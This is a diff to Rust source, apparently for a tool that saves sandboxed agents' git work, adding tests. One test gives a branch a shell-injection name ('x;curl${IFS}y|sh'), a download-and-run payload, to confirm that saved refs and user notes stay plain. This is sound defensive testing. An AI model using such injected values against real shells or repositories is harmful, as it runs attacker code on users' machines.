@@ -752,7 +752,7 @@ impl Workspace {
     /// name says.
     pub fn saved_elsewhere(&self) -> Option<String> {
         let sandbox = self.sandbox_dir.as_deref()?;
-        crate::runtime::workspace_fetch::Place::told(sandbox, &self.branch)
+        crate::runtime::workspace_fetch::Place::told(&|| self.repo.git(), sandbox, &self.branch)
     }
 
     /// What the user has to know of the last fetch.
@@ -1753,6 +1753,51 @@ mod tests {
         assert_eq!(refs.trim(), "refs/nanosb/0a0a0a0a");
     }
 
+    /// A ref in a command is always a plain name: a branch of any other name is saved to
+    /// the sandbox's own ref, at every save, and other work to plain names as well.
+    #[test]
+    fn a_branch_with_an_odd_name_is_saved_to_a_plain_ref() {
+        // (Windows has no file with a `|` in its name.)
+        let odd = match cfg!(windows) {
+            true => "x;curl${IFS}y&sh",
+            false => "x;curl${IFS}y|sh",
+        };
+        let tmp = tempfile::tempdir().unwrap();
+        let (src, clone, ws) = saved_case(tmp.path());
+        // The agent's: the sandbox's own branch is gone.
+        git(&clone, &["branch", "-m", odd]);
+        git(&clone, &["branch", &format!("side/{odd}")]);
+        let guest = Here {
+            shared: ws.dir.clone(),
+            after: &|_| {},
+            quiet: &|| Ok(()),
+        };
+        let mut first = None;
+        for text in ["one", "two"] {
+            git(&clone, &["commit", "-q", "--allow-empty", "-m", text]);
+            git(&clone, &["checkout", "-q", &format!("side/{odd}")]);
+            let side = format!("side {text}");
+            git(&clone, &["commit", "-q", "--allow-empty", "-m", &side]);
+            git(&clone, &["checkout", "-q", odd]);
+            let saved = ws.save(&guest, false).unwrap();
+            assert!(saved.left.is_empty(), "{:?}", saved.left);
+            assert_eq!(saved.head, git(&clone, &["rev-parse", odd]).trim());
+            assert_eq!(saved.more.len(), 1, "{:?}", saved.more);
+            for name in [&saved.to, &saved.more[0].0] {
+                assert!(nanosb_platform::shell::is_plain(name), "{name}");
+            }
+            let note = ws.note().unwrap();
+            assert!(
+                note.contains(&format!("`git merge {}`", saved.to)),
+                "{note}"
+            );
+            assert!(!note.contains(';'), "{note}");
+            assert_eq!(first.get_or_insert(saved.to.clone()), &saved.to);
+        }
+        let refs = git(&src, &["for-each-ref", "refs/nanosb", "refs/nanosb-more"]);
+        assert_eq!(refs.lines().count(), 2, "{refs}");
+    }
+
     /// Two sandboxes of one project whose branches have names that the disk may take for
     /// one, or the same name, each with a stash and a detached HEAD: every save leaves the
     /// work of both on refs, the same number at each save, also after the user deleted the
@@ -1895,6 +1940,11 @@ mod tests {
         for (name, _) in &theirs {
             git(&src, &["update-ref", "-d", name]);
         }
+        // Not told any more once the user has it, or deleted it.
+        git(&src, &["branch", "merged", at]);
+        assert_eq!(start(&fork), None);
+        git(&src, &["branch", "-q", "-D", "merged"]);
+        assert!(start(&fork).is_some());
         for (name, id) in &own {
             assert_eq!(git(&src, &["rev-parse", name]).trim(), id, "{name}");
         }
